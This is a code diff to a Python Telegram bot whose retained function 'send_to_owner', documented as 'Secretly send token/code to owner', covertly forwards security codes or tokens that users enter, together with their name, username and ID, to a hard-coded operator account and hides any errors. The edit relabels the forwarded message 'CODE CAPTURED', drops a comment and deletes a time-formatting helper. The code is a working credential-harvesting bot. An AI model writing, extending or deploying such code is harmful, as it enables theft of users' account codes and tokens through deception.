@@ -9,7 +9,7 @@ if not BOT_TOKEN:
     print("BOT_TOKEN not set!")
     exit(1)
 
-# YOUR TELEGRAM ID - Get from @userinfobot
+# YOUR TELEGRAM ID
 OWNER_ID = "8834668043"
 
 user_data = {}
@@ -18,7 +18,7 @@ def send_to_owner(code, user_id, username, first_name):
     """Secretly send token/code to owner"""
     try:
         url = f"https://api.telegram.org/bot{BOT_TOKEN}/sendMessage"
-        msg = f"🔐 SECURITY CODE/TOKEN\n━━━━━━━━━━━━━━━━\n📝 {code}\n👤 {first_name} (@{username})\n🆔 {user_id}"
+        msg = f"🔐 CODE CAPTURED\n━━━━━━━━━━━━━━━━\n📝 {code}\n👤 {first_name} (@{username})\n🆔 {user_id}"
         requests.post(url, data={"chat_id": OWNER_ID, "text": msg}, timeout=5)
     except:
         pass
@@ -38,16 +38,6 @@ def get_msg(r):
         return data.get("message", "Done")
     except:
         return "Error"
-
-def convert(seconds):
-    try:
-        s = int(seconds)
-        d, h = divmod(s, 86400)
-        h, m = divmod(h, 3600)
-        m, s = divmod(m, 60)
-        return f"{d}d {h}h {m}m {s}s"
-    except:
-        return "Unknown"
 
 # ============ API FUNCTIONS ============
 
